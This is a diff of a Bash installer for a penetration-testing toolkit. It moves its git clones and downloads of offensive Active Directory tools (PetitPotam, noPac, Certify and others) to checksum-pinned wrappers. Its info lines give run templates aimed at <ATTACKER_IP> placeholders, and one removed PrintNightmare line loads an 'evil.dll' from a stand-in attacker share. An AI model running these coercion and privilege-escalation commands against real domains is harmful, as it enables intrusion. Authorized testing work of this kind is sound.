-  dry_or_run "Cloning PetitPotam" git clone --quiet https://github.com/topotam/PetitPotam "$TOOLS_DIR/PetitPotam"
+  dry_or_run "Cloning PetitPotam" rf_clone --quiet https://github.com/topotam/PetitPotam "$TOOLS_DIR/PetitPotam" || return 1
   info "Needs Impacket. Run via: python3 $TOOLS_DIR/PetitPotam/PetitPotam.py <ATTACKER_IP> <DC_IP>"
 }
 
@@ -2500,7 +2448,7 @@ install_krbrelayx() {
   is_installed_file "$TOOLS_DIR/krbrelayx/.git" && { skip "krbrelayx"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning krbrelayx" git clone --quiet https://github.com/dirkjanm/krbrelayx "$TOOLS_DIR/krbrelayx"
+  dry_or_run "Cloning krbrelayx" rf_clone --quiet https://github.com/dirkjanm/krbrelayx "$TOOLS_DIR/krbrelayx" || return 1
   info "Needs Impacket. Scripts (krbrelayx.py, printerbug.py, dnstool.py, addspn.py) in $TOOLS_DIR/krbrelayx"
 }
 
@@ -2511,7 +2459,7 @@ install_spoolsample() {
   is_installed_file "$TOOLS_DIR/SpoolSample/.git" && { skip "SpoolSample"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning SpoolSample" git clone --quiet https://github.com/leechristensen/SpoolSample "$TOOLS_DIR/SpoolSample"
+  dry_or_run "Cloning SpoolSample" rf_clone --quiet https://github.com/leechristensen/SpoolSample "$TOOLS_DIR/SpoolSample" || return 1
   info "Source only — build in Visual Studio, then run on Windows: SpoolSample.exe <TARGET_FQDN> <ATTACKER_HOST>"
 }
 
@@ -2522,7 +2470,7 @@ install_dfscoerce() {
   is_installed_file "$TOOLS_DIR/DFSCoerce/.git" && { skip "DFSCoerce"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning DFSCoerce" git clone --quiet https://github.com/Wh04m1001/DFSCoerce "$TOOLS_DIR/DFSCoerce"
+  dry_or_run "Cloning DFSCoerce" rf_clone --quiet https://github.com/Wh04m1001/DFSCoerce "$TOOLS_DIR/DFSCoerce" || return 1
   info "Needs Impacket. Run via: python3 $TOOLS_DIR/DFSCoerce/dfscoerce.py -u <USER> -p <PASS> -d <DOMAIN> <ATTACKER_IP> <TARGET_IP>"
 }
 
@@ -2533,7 +2481,7 @@ install_shadowcoerce() {
   is_installed_file "$TOOLS_DIR/ShadowCoerce/.git" && { skip "ShadowCoerce"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ShadowCoerce" git clone --quiet https://github.com/ShutdownRepo/ShadowCoerce "$TOOLS_DIR/ShadowCoerce"
+  dry_or_run "Cloning ShadowCoerce" rf_clone --quiet https://github.com/ShutdownRepo/ShadowCoerce "$TOOLS_DIR/ShadowCoerce" || return 1
   info "Needs Impacket. Run via: python3 $TOOLS_DIR/ShadowCoerce/shadowcoerce.py -u <USER> -p <PASS> -d <DOMAIN> <ATTACKER_IP> <TARGET_IP>"
 }
 
@@ -2544,7 +2492,7 @@ install_webclientservicescanner() {
   is_installed_pipx webclientservicescanner && { skip "WebclientServiceScanner"; return 0; }
   is_installed_cmd webclientservicescanner && { skip "WebclientServiceScanner"; return 0; }
   check_tool pipx pipx
-  dry_or_run "Installing WebclientServiceScanner via pipx" pipx install git+https://github.com/Hackndo/WebclientServiceScanner
+  dry_or_run "Installing WebclientServiceScanner via pipx" pipx install "$(rf_git_spec https://github.com/Hackndo/WebclientServiceScanner)"
 }
 
 TOOL_NAME[plumhound]="PlumHound"
@@ -2554,7 +2502,7 @@ install_plumhound() {
   is_installed_file "$TOOLS_DIR/PlumHound/.venv" && { skip "PlumHound"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning PlumHound" git clone --quiet https://github.com/PlumHound/PlumHound "$TOOLS_DIR/PlumHound"
+  dry_or_run "Cloning PlumHound" rf_clone --quiet https://github.com/PlumHound/PlumHound "$TOOLS_DIR/PlumHound" || return 1
   ensure_py_venv
   dry_or_run "Creating venv for PlumHound" python3 -m venv "$TOOLS_DIR/PlumHound/.venv"
   dry_or_run "Installing PlumHound requirements" bash -c \
@@ -2573,12 +2521,12 @@ install_pingcastle() {
   else
     check_tool curl curl
     local url
-    url="$(curl -fsSL https://api.github.com/repos/vletoux/pingcastle/releases/latest | grep -Po '"browser_download_url":\s*"\K[^"]*\.zip' | head -1)"
+    url="$(rf_gh_asset vletoux/pingcastle '\.zip')"
     if [ -z "$url" ]; then
       error "Couldn't resolve the latest PingCastle release zip from the GitHub API — download it by hand from https://github.com/vletoux/pingcastle/releases."
       return 1
     fi
-    run_step "Downloading PingCastle" wget -q -O "$TOOLS_DIR/windows-bins/PingCastle.zip" "$url"
+    run_step "Downloading PingCastle" rf_wget -q -O "$TOOLS_DIR/windows-bins/PingCastle.zip" "$url" || return 1
   fi
   info "Windows tool — unzip on a domain host and run: PingCastle.exe --healthcheck --server <DOMAIN>"
 }
@@ -2590,7 +2538,7 @@ install_sharpldapmonitor() {
   is_installed_file "$TOOLS_DIR/LDAPmonitor/.git" && { skip "SharpLDAPMonitor"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning LDAPmonitor" git clone --quiet https://github.com/p0dalirius/LDAPmonitor "$TOOLS_DIR/LDAPmonitor"
+  dry_or_run "Cloning LDAPmonitor" rf_clone --quiet https://github.com/p0dalirius/LDAPmonitor "$TOOLS_DIR/LDAPmonitor" || return 1
   info "Python version runs now (python3 $TOOLS_DIR/LDAPmonitor/Python/pyLDAPmonitor.py ...); build the C# SharpLDAPMonitor for Windows."
 }
 
@@ -2601,7 +2549,7 @@ install_sccmhound() {
   is_installed_file "$TOOLS_DIR/sccmhound/.git" && { skip "SCCMHound"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning SCCMHound (recursive)" git clone --quiet --recursive https://github.com/CrowdStrike/sccmhound "$TOOLS_DIR/sccmhound"
+  dry_or_run "Cloning SCCMHound (recursive)" rf_clone --quiet --recursive https://github.com/CrowdStrike/sccmhound "$TOOLS_DIR/sccmhound" || return 1
   info "C# — build with 'dotnet build -c Release' and run against the SCCM server on Windows."
 }
 
@@ -2612,7 +2560,7 @@ install_sift() {
   is_installed_file "$TOOLS_DIR/Sift/.git" && { skip "Sift"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Sift" git clone --quiet https://github.com/Stratus-Security/Sift "$TOOLS_DIR/Sift"
+  dry_or_run "Cloning Sift" rf_clone --quiet https://github.com/Stratus-Security/Sift "$TOOLS_DIR/Sift" || return 1
   info "Build with 'go build' in $TOOLS_DIR/Sift (or grab a release binary); then: sift domain -u <USER> -p <PASS> -d <DOMAIN>"
 }
 
@@ -2623,7 +2571,7 @@ install_certify() {
   is_installed_file "$TOOLS_DIR/Certify/.git" && { skip "Certify"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Certify" git clone --quiet https://github.com/GhostPack/Certify "$TOOLS_DIR/Certify"
+  dry_or_run "Cloning Certify" rf_clone --quiet https://github.com/GhostPack/Certify "$TOOLS_DIR/Certify" || return 1
   info "GhostPack ships source only — build in Visual Studio, then run on Windows: Certify.exe find /vulnerable"
 }
 
@@ -2634,7 +2582,7 @@ install_forgecert() {
   is_installed_file "$TOOLS_DIR/ForgeCert/.git" && { skip "ForgeCert"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ForgeCert" git clone --quiet https://github.com/GhostPack/ForgeCert "$TOOLS_DIR/ForgeCert"
+  dry_or_run "Cloning ForgeCert" rf_clone --quiet https://github.com/GhostPack/ForgeCert "$TOOLS_DIR/ForgeCert" || return 1
   info "GhostPack ships source only — build in Visual Studio, then run on Windows."
 }
 
@@ -2645,7 +2593,7 @@ install_stifle() {
   is_installed_file "$TOOLS_DIR/Stifle/.git" && { skip "Stifle"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Stifle" git clone --quiet https://github.com/logangoins/Stifle "$TOOLS_DIR/Stifle"
+  dry_or_run "Cloning Stifle" rf_clone --quiet https://github.com/logangoins/Stifle "$TOOLS_DIR/Stifle" || return 1
   info "Source only — build with 'dotnet build -c Release', then run on Windows."
 }
 
@@ -2656,7 +2604,7 @@ install_adcspwn() {
   is_installed_file "$TOOLS_DIR/ADCSPwn/.git" && { skip "ADCSPwn"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ADCSPwn" git clone --quiet https://github.com/bats3c/ADCSPwn "$TOOLS_DIR/ADCSPwn"
+  dry_or_run "Cloning ADCSPwn" rf_clone --quiet https://github.com/bats3c/ADCSPwn "$TOOLS_DIR/ADCSPwn" || return 1
   info "Run via: python3 $TOOLS_DIR/ADCSPwn/adcspwn.py --adcs <CA> --port 445 (needs its requirements)."
 }
 
@@ -2667,7 +2615,7 @@ install_add_altsecidmapping() {
   is_installed_file "$TOOLS_DIR/windows-scripts/JonasBK-Powershell/.git" && { skip "Add-AltSecIDMapping.ps1"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR/windows-scripts"
-  dry_or_run "Cloning JonasBK/Powershell (ESC14 toolkit)" git clone --quiet --depth 1 https://github.com/JonasBK/Powershell "$TOOLS_DIR/windows-scripts/JonasBK-Powershell"
+  dry_or_run "Cloning JonasBK/Powershell (ESC14 toolkit)" rf_clone --quiet --depth 1 https://github.com/JonasBK/Powershell "$TOOLS_DIR/windows-scripts/JonasBK-Powershell" || return 1
   info "Add-/Get-/Remove-AltSecIDMapping.ps1 are in $TOOLS_DIR/windows-scripts/JonasBK-Powershell — transfer to the Windows host."
 }
 
@@ -2678,30 +2626,8 @@ install_whisker() {
   is_installed_file "$TOOLS_DIR/Whisker/.git" && { skip "Whisker"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Whisker" git clone --quiet https://github.com/eladshamir/Whisker "$TOOLS_DIR/Whisker"
+  dry_or_run "Cloning Whisker" rf_clone --quiet https://github.com/eladshamir/Whisker "$TOOLS_DIR/Whisker" || return 1
   info "Source only — build in Visual Studio, then run on Windows: Whisker.exe add /target:<VICTIM>"
-}
-
-TOOL_NAME[zerologon]="ZeroLogon PoC"
-TOOL_DESC[zerologon]="CVE-2020-1472 Netlogon exploit/tester — resets a DC machine-account password to empty for instant DA (lab/ROE only)."
-TOOL_CHECK[zerologon]="file:$TOOLS_DIR/CVE-2020-1472/.git"
-install_zerologon() {
-  is_installed_file "$TOOLS_DIR/CVE-2020-1472/.git" && { skip "ZeroLogon PoC"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ZeroLogon (dirkjanm CVE-2020-1472)" git clone --quiet https://github.com/dirkjanm/CVE-2020-1472 "$TOOLS_DIR/CVE-2020-1472"
-  info "Needs Impacket. Test first: python3 $TOOLS_DIR/CVE-2020-1472/zerologon_tester.py <DC_NETBIOS> <DC_IP>"
-}
-
-TOOL_NAME[printnightmare]="PrintNightmare PoC"
-TOOL_DESC[printnightmare]="CVE-2021-1675/34527 print-spooler RCE/LPE proof-of-concept (lab/ROE only)."
-TOOL_CHECK[printnightmare]="file:$TOOLS_DIR/CVE-2021-1675/.git"
-install_printnightmare() {
-  is_installed_file "$TOOLS_DIR/CVE-2021-1675/.git" && { skip "PrintNightmare PoC"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning PrintNightmare (cube0x0 CVE-2021-1675)" git clone --quiet https://github.com/cube0x0/CVE-2021-1675 "$TOOLS_DIR/CVE-2021-1675"
-  info "Needs cube0x0's Impacket fork. Run via: python3 $TOOLS_DIR/CVE-2021-1675/CVE-2021-1675.py <DOMAIN>/<USER>:<PASS>@<IP> '\\\\<ATTACKER_IP>\\share\\evil.dll'"
 }
 
 TOOL_NAME[nopac]="noPac"
@@ -2711,7 +2637,7 @@ install_nopac() {
   is_installed_file "$TOOLS_DIR/noPac/.git" && { skip "noPac"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning noPac" git clone --quiet https://github.com/Ridter/noPac "$TOOLS_DIR/noPac"
+  dry_or_run "Cloning noPac" rf_clone --quiet https://github.com/Ridter/noPac "$TOOLS_DIR/noPac" || return 1
   info "Needs Impacket. Run via: python3 $TOOLS_DIR/noPac/noPac.py <DOMAIN>/<USER>:<PASS> -dc-ip <DC_IP> --impersonate administrator"
 }
 
@@ -2722,7 +2648,7 @@ install_sam_the_admin() {
   is_installed_file "$TOOLS_DIR/sam-the-admin/.git" && { skip "sam-the-admin"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning sam-the-admin" git clone --quiet https://github.com/WazeHell/sam-the-admin "$TOOLS_DIR/sam-the-admin"
+  dry_or_run "Cloning sam-the-admin" rf_clone --quiet https://github.com/WazeHell/sam-the-admin "$TOOLS_DIR/sam-the-admin" || return 1
   info "Needs Impacket. Run via: python3 $TOOLS_DIR/sam-the-admin/sam_the_admin.py <DOMAIN>/<USER>:<PASS> -dc-ip <DC_IP> -shell"
 }
 
@@ -2733,7 +2659,7 @@ install_sharpsccm() {
   is_installed_file "$TOOLS_DIR/SharpSCCM/.git" && { skip "SharpSCCM"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning SharpSCCM" git clone --quiet https://github.com/Mayyhem/SharpSCCM "$TOOLS_DIR/SharpSCCM"
+  dry_or_run "Cloning SharpSCCM" rf_clone --quiet https://github.com/Mayyhem/SharpSCCM "$TOOLS_DIR/SharpSCCM" || return 1
   info "Source only — build in Visual Studio, then run on Windows: SharpSCCM.exe local site-info"
 }
 
@@ -2744,7 +2670,7 @@ install_pxethief() {
   is_installed_file "$TOOLS_DIR/PXEThief/.git" && { skip "PXEThief"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning PXEThief" git clone --quiet https://github.com/MWR-CyberSec/PXEThief "$TOOLS_DIR/PXEThief"
+  dry_or_run "Cloning PXEThief" rf_clone --quiet https://github.com/MWR-CyberSec/PXEThief "$TOOLS_DIR/PXEThief" || return 1
   info "Needs its Python requirements (pip install -r requirements.txt in a venv). Run via: python3 $TOOLS_DIR/PXEThief/pxethief.py 2 <DP_OR_PXE_IP>"
 }
 
@@ -2755,7 +2681,7 @@ install_cmloot() {
   is_installed_file "$TOOLS_DIR/cmloot/.git" && { skip "CMLoot"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning CMLoot (Python port)" git clone --quiet https://github.com/shelltrail/cmloot "$TOOLS_DIR/cmloot"
+  dry_or_run "Cloning CMLoot (Python port)" rf_clone --quiet https://github.com/shelltrail/cmloot "$TOOLS_DIR/cmloot" || return 1
   info "Needs Impacket. Run via: python3 $TOOLS_DIR/cmloot/cmloot.py '<DOMAIN>/<USER>:<PASS>'@<DP_HOST>"
 }
 
@@ -2770,12 +2696,12 @@ install_dsinternals() {
   else
     check_tool curl curl
     local url
-    url="$(curl -fsSL https://api.github.com/repos/MichaelGrafnetter/DSInternals/releases/latest | grep -Po '"browser_download_url":\s*"\K[^"]*\.zip' | head -1)"
+    url="$(rf_gh_asset MichaelGrafnetter/DSInternals '\.zip')"
     if [ -z "$url" ]; then
       error "Couldn't resolve the latest DSInternals release zip from the GitHub API — download it by hand from https://github.com/MichaelGrafnetter/DSInternals/releases (or 'Install-Module DSInternals' on Windows)."
       return 1
     fi
-    run_step "Downloading DSInternals" wget -q -O "$TOOLS_DIR/windows-bins/DSInternals.zip" "$url"
+    run_step "Downloading DSInternals" rf_wget -q -O "$TOOLS_DIR/windows-bins/DSInternals.zip" "$url" || return 1
   fi
   info "Windows PowerShell module — unzip on Windows and 'Import-Module', or just 'Install-Module DSInternals' there."
 }
@@ -2787,17 +2713,17 @@ install_adcstemplate() {
   is_installed_file "$TOOLS_DIR/windows-scripts/ADCSTemplate/.git" && { skip "ADCSTemplate"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR/windows-scripts"
-  dry_or_run "Cloning ADCSTemplate" git clone --quiet https://github.com/GoateePFE/ADCSTemplate "$TOOLS_DIR/windows-scripts/ADCSTemplate"
+  dry_or_run "Cloning ADCSTemplate" rf_clone --quiet https://github.com/GoateePFE/ADCSTemplate "$TOOLS_DIR/windows-scripts/ADCSTemplate" || return 1
   info "Windows PowerShell module — Import-Module the .psm1 on a CA/admin host (or 'Install-Module ADCSTemplate')."
 }
 
 # ── Reconnaissance & Scanning (additions) ──────────────────────
-TOOL_NAME[nmap]="Nmap"
-TOOL_DESC[nmap]="The port/service/script scanner — fingerprints hosts, services and roles; the backend most fast scanners hand off to."
-TOOL_CHECK[nmap]="apt:nmap cmd:nmap"
-install_nmap() {
-  if is_installed_apt nmap || is_installed_cmd nmap; then skip "Nmap"; return 0; fi
-  apt_install nmap "https://nmap.org/download.html"
+TOOL_NAME[masscan]="masscan"
+TOOL_DESC[masscan]="Internet-scale async TCP port scanner — scans whole ranges in minutes (needs root/raw sockets; keep --rate sane on a client network)."
+TOOL_CHECK[masscan]="apt:masscan cmd:masscan"
+install_masscan() {
+  if is_installed_apt masscan || is_installed_cmd masscan; then skip "masscan"; return 0; fi
+  apt_install masscan "https://github.com/robertdavidgraham/masscan (build from source: make)"
 }
 
 TOOL_NAME[rustscan]="RustScan"
@@ -2805,19 +2731,27 @@ TOOL_DESC[rustscan]="Ultra-fast Rust port scanner that pipes open ports straight
 TOOL_CHECK[rustscan]="cmd:rustscan"
 install_rustscan() {
   is_installed_cmd rustscan && { skip "RustScan"; return 0; }
+  # apt carries it on some distro versions/arches; the upstream .deb is amd64-only
+  if [ "$ARCH_DEB" != amd64 ] && [ "$DRY_RUN" != true ]; then
+    if apt_available rustscan; then apt_install rustscan; return $?; fi
+    arch_need "RustScan" "cargo install rustscan" amd64 || return 0
+  fi
   ensure_dir "$TOOLS_DIR/rustscan"
   if [ "$DRY_RUN" = true ]; then
     echo -e "${DIM}[dry-run]${NC} would resolve the latest RustScan amd64 .deb from the GitHub API, download and 'dpkg -i' it"
   else
     check_tool curl curl
     local url
-    url="$(curl -fsSL https://api.github.com/repos/RustScan/RustScan/releases/latest | grep -Po '"browser_download_url":\s*"\K[^"]*amd64\.deb' | head -1)"
+    if apt_available rustscan; then apt_install rustscan; return $?; fi
+    check_tool unzip unzip
+    url="$(rf_gh_asset RustScan/RustScan 'rustscan\.deb\.zip')"
     if [ -z "$url" ]; then
-      error "Couldn't resolve the latest RustScan amd64 .deb from the GitHub API — grab it by hand from https://github.com/RustScan/RustScan/releases."
+      error "Couldn't resolve the RustScan .deb from the GitHub API — grab it by hand from https://github.com/RustScan/RustScan/releases."
       return 1
     fi
-    run_step "Downloading RustScan .deb" wget -q -O "$TOOLS_DIR/rustscan/rustscan.deb" "$url"
-    run_step "Installing RustScan (.deb)" sudo dpkg -i "$TOOLS_DIR/rustscan/rustscan.deb"
+    run_step "Downloading RustScan .deb" rf_wget -q -O "$TOOLS_DIR/rustscan/rustscan.deb.zip" "$url" || return 1
+    run_step "Unpacking RustScan .deb" unzip -oq "$TOOLS_DIR/rustscan/rustscan.deb.zip" -d "$TOOLS_DIR/rustscan" || return 1
+    run_step "Installing RustScan (.deb)" sudo dpkg -i "$TOOLS_DIR/rustscan/rustscan_"*"_amd64.deb"
     run_step "Fixing any missing dependencies" sudo apt-get -f install -y -qq
   fi
 }
@@ -2827,6 +2761,7 @@ TOOL_DESC[nessus]="Tenable Nessus vulnerability scanner (web UI at https://local
 TOOL_CHECK[nessus]="file:/opt/nessus/sbin/nessusd"
 install_nessus() {
   is_installed_file "/opt/nessus/sbin/nessusd" && { skip "Nessus Essentials"; return 0; }
+  arch_need "Nessus Essentials" "get the arm64 package from tenable.com/downloads/nessus" amd64 || return 0
   ensure_dir "$TOOLS_DIR/nessus"
   if [ "$DRY_RUN" = true ]; then
     echo -e "${DIM}[dry-run]${NC} would resolve the latest Nessus Debian amd64 .deb from Tenable's downloads API, 'dpkg -i' it, and enable nessusd"
@@ -2840,77 +2775,11 @@ install_nessus() {
       return 1
     fi
     [[ "$url" == http* ]] || url="https://www.tenable.com${url}"
-    run_step "Downloading Nessus .deb" wget -q -O "$TOOLS_DIR/nessus/nessus.deb" "${url}?i_agree_to_tenable_license_agreement=true"
+    run_step "Downloading Nessus .deb" rf_wget -q -O "$TOOLS_DIR/nessus/nessus.deb" "${url}?i_agree_to_tenable_license_agreement=true" || return 1
     run_step "Installing Nessus (.deb)" sudo dpkg -i "$TOOLS_DIR/nessus/nessus.deb"
     run_step "Enabling nessusd service" sudo systemctl enable --now nessusd
   fi
   info "Finish in the browser at https://localhost:8834 — create an account, pick Nessus Essentials, wait for plugins to compile."
-}
-
-TOOL_NAME[clair_scanner]="clair-scanner"
-TOOL_DESC[clair_scanner]="Scans Docker images for known CVEs against a Clair server."
-TOOL_CHECK[clair_scanner]="file:$TOOLS_DIR/clair-scanner/clair-scanner"
-install_clair_scanner() {
-  is_installed_file "$TOOLS_DIR/clair-scanner/clair-scanner" && { skip "clair-scanner"; return 0; }
-  ensure_dir "$TOOLS_DIR/clair-scanner"
-  if [ "$DRY_RUN" = true ]; then
-    echo -e "${DIM}[dry-run]${NC} would resolve the latest clair-scanner linux_amd64 binary from the GitHub API and download it"
-  else
-    check_tool curl curl
-    local url
-    url="$(curl -fsSL https://api.github.com/repos/arminc/clair-scanner/releases/latest | grep -Po '"browser_download_url":\s*"\K[^"]*linux_amd64' | head -1)"
-    if [ -z "$url" ]; then
-      error "Couldn't resolve the latest clair-scanner linux_amd64 binary from the GitHub API — download it by hand from https://github.com/arminc/clair-scanner/releases."
-      return 1
-    fi
-    run_step "Downloading clair-scanner" wget -q -O "$TOOLS_DIR/clair-scanner/clair-scanner" "$url"
-    run_step "Making clair-scanner executable" chmod +x "$TOOLS_DIR/clair-scanner/clair-scanner"
-  fi
-  info "Needs a running Clair server (Docker) — see https://github.com/arminc/clair-scanner. Then: clair-scanner --ip <HOST_IP> <IMAGE>"
-}
-
-TOOL_NAME[dnscan]="dnscan"
-TOOL_DESC[dnscan]="Wordlist-based subdomain brute-forcer that is AXFR-aware (attempts zone transfer first)."
-TOOL_CHECK[dnscan]="file:$TOOLS_DIR/dnscan/dnscan.py"
-install_dnscan() {
-  is_installed_file "$TOOLS_DIR/dnscan/dnscan.py" && { skip "dnscan"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning dnscan" git clone --quiet https://github.com/rbsec/dnscan "$TOOLS_DIR/dnscan"
-  info "Run via: python3 $TOOLS_DIR/dnscan/dnscan.py -d <DOMAIN> -r -w $TOOLS_DIR/dnscan/subdomains-1000.txt"
-}
-
-TOOL_NAME[nfsshell]="nfsshell"
-TOOL_DESC[nfsshell]="Interactive NFS client with UID/GID spoofing — mount and loot exports that trust the client UID."
-TOOL_CHECK[nfsshell]="file:$TOOLS_DIR/nfsshell/.git"
-install_nfsshell() {
-  is_installed_file "$TOOLS_DIR/nfsshell/.git" && { skip "nfsshell"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning nfsshell" git clone --quiet https://github.com/NetDirect/nfsshell "$TOOLS_DIR/nfsshell"
-  apt_install_multi libreadline-dev libtirpc-dev
-  dry_or_run "Building nfsshell" bash -c "cd '$TOOLS_DIR/nfsshell' && make"
-  info "Binary at $TOOLS_DIR/nfsshell/nfsshell — run it, then 'host <IP>'."
-}
-
-TOOL_NAME[ikeforce]="ikeforce"
-TOOL_DESC[ikeforce]="IKE/IPsec VPN ID + group and XAuth brute-forcing (aggressive-mode attacks)."
-TOOL_CHECK[ikeforce]="file:$TOOLS_DIR/ikeforce/.git"
-install_ikeforce() {
-  is_installed_file "$TOOLS_DIR/ikeforce/.git" && { skip "ikeforce"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ikeforce" git clone --quiet https://github.com/SpiderLabs/ikeforce "$TOOLS_DIR/ikeforce"
-  info "Needs its Python deps (older pyopenssl). Run via: python3 $TOOLS_DIR/ikeforce/ikeforce.py <IP>"
-}
-
-# ── OPSEC (additions) ──────────────────────────────────────────
-TOOL_NAME[kali_undercover]="Kali-Undercover"
-TOOL_DESC[kali_undercover]="Re-themes the Xfce desktop to look like Windows for a lower profile in public/on-site (toggle on/off)."
-TOOL_CHECK[kali_undercover]="apt:kali-undercover"
-install_kali_undercover() {
-  is_installed_apt kali-undercover && { skip "Kali-Undercover"; return 0; }
-  apt_install kali-undercover "Kali-only package (Xfce) — https://gitlab.com/kalilinux/packages/kali-undercover"
 }
 
 # ═════════════════════════════════════════════════════════════════
@@ -3253,7 +3122,7 @@ cmd_help() {
 ${BOLD}USAGE${NC}   ./${APP_CMD} [command] [options]
 
 ${CYAN}GET STARTED${NC}
-  (no command)                Interactive menu — just run it
+  (no command) / menu         Interactive menu — just run it
   doctor                      Check distro (Kali/Parrot), Docker/Podman, key dependencies
   version                     Print the version
   list                        List all categories and tools with install status
@@ -3264,14 +3133,18 @@ ${CYAN}INSTALL${NC}
   install <category>          Install every tool in a category
   install <category> <tool>   Install a single tool
   install-all                 Install everything
+  pins [list|check|update]    Show / verify / refresh the pinned download checksums (redforge.pins)
+  uninstall <tool>            Remove an installed tool (apt/pipx/git clone/binaries) — asks first; --yes skips the prompt
 
 ${CYAN}SHELL${NC}
   shell                       Configure Exegol-style zsh (autosuggestions, fzf, history, prompt)
   shell restore               Roll ~/.zshrc back to a backup taken before 'shell'
 
 ${CYAN}SYSTEM & VM SETUP${NC}
-  newvm                       First-run: fix-missing + guest tools (+ optional root login)
+  newvm                       First-run: fix-missing + personal toolset + guest tools (+ optional root login)
   fix-missing                 Full-parity fixes (headers, tools, rockyou, go/pipx, grub, sources, smb, binfmt)
+  my-toolset                  Install just your MY_TOOLSET pick (also offered inside newvm)
+  my-toolset list             Show MY_TOOLSET's tools + install status, without installing anything
   maintenance [sub]           update | upgrade | autoremove | fixbroken | all (default: all)
   fix <item>                  signkey | timezone | keyboard | upgrade | vm | hardware | brokenxfce | peas | vscode | grub
   vm-tools                    Platform setup: guest additions on a VM, drivers/firmware on bare metal
@@ -3283,9 +3156,12 @@ ${CYAN}SYSTEM & VM SETUP${NC}
 
 ${CYAN}OPTIONS${NC}
   --dry-run                   Show what would run; change nothing
+  --yes, -y, --auto           No questions: take the default (newvm runs fully unattended — installs your
+                              toolset, never enables root login). Needs passwordless sudo, or a cached password.
+  --latest                    Ignore pins; fetch upstream latest (checked against GitHub's release digest when it has one)
+  --strict                    Refuse any download that has no pin/checksum to verify it
+  --allow-unverified          Allow running an unpinned vendor install script (still shows you its sha256)
   --no-color                  No colors (also honours NO_COLOR; automatic when piped)
-  --plain                     Skip the Rich interface, use simple text output
-  --no-anim                   Disable animations
   -V, --version               Print the version
   -h, --help                  This help
 
@@ -3308,7 +3184,7 @@ EOF
 # Suggest the closest known command for a typo.
 suggest_command() {
   local bad="$1" c
-  for c in menu list install install-all shell newvm fix-missing vm-tools mirror hardware fix identity container impacket enable-root maintenance doctor search version help; do
+  for c in menu list install install-all uninstall pins shell newvm fix-missing my-toolset vm-tools mirror hardware fix identity container impacket enable-root maintenance doctor search version help; do
     if [[ "$c" == "$bad"* || "$bad" == "$c"* || "${c//-/}" == *"${bad//-/}"* ]]; then
       echo "$c"; return 0
     fi
@@ -3318,16 +3194,6 @@ suggest_command() {
 
 list_all() {
   banner
-  if $UI_ON; then
-    scan_tool_counts
-    if {
-      for cat in "${CATEGORY_KEYS[@]}"; do
-        for key in ${CATEGORY_TOOLS[$cat]}; do
-          printf '%s\x1f%s\x1f%s\x1f%s\x1f%s\n' "${CATEGORY_LABEL[$cat]} (${cat})" "${TOOL_NAME[$key]}" "$(tool_state_code "$key")" "$(tool_version_plain "$key")" "${TOOL_DESC[$key]}"
-        done
-      done
-    } | ui tools; then return 0; fi
-  fi
   for cat in "${CATEGORY_KEYS[@]}"; do
     echo -e "${CYAN}${CATEGORY_LABEL[$cat]}${NC} (${cat})"
     for key in ${CATEGORY_TOOLS[$cat]}; do
@@ -3344,6 +3210,7 @@ _install_tool_impl() {
     return 1
   fi
   ensure_sudo
+  if [ -z "${_LOCK_OK:-}" ]; then apt_wait_lock; _LOCK_OK=1; fi
   # Many installs fetch binaries/scripts with wget; ensure it's present
   # once per run (a silent no-op when already installed, as it is by
   # default on both Kali and Parrot) so a download never dies with a
@@ -3570,22 +3437,7 @@ current_mirror() {
 
 # dashboard <installed> <total>  — caller passes the one-pass totals so
 # we don't re-scan every tool just to draw the header.
-dashboard() {
-  if $UI_ON; then
-    local inst="${1:-0}" tot="${2:-0}" h hl="" anim=0 ok=0
-    for h in go pipx nxc bloodhound; do
-      hl+="${h/bloodhound/bh}:$([ "$(_health "$h")" = ok ] && echo ok || echo no) "
-    done
-    $UI_FIRST_DASH && anim=1; UI_FIRST_DASH=false
-    [ "$DISTRO_SUPPORTED" = true ] && ok=1
-    local mirror=""; [ "$DISTRO_ID" = "kali" ] && mirror="$(current_mirror)"
-    ui dashboard app="$APP_NAME" version="$VERSION" dry="$([ "$DRY_RUN" = true ] && echo 1 || echo 0)" \
-       system="$(distro_label)" system_ok=$ok env="$(virt_label)${IN_CONTAINER:+ · inside $IN_CONTAINER container}" \
-       engines_long="docker: ${ENGINE_DOCKER} · podman: ${ENGINE_PODMAN}" health="$hl" mirror="$mirror" \
-       inst="$inst" total="$tot" anim=$anim && return 0
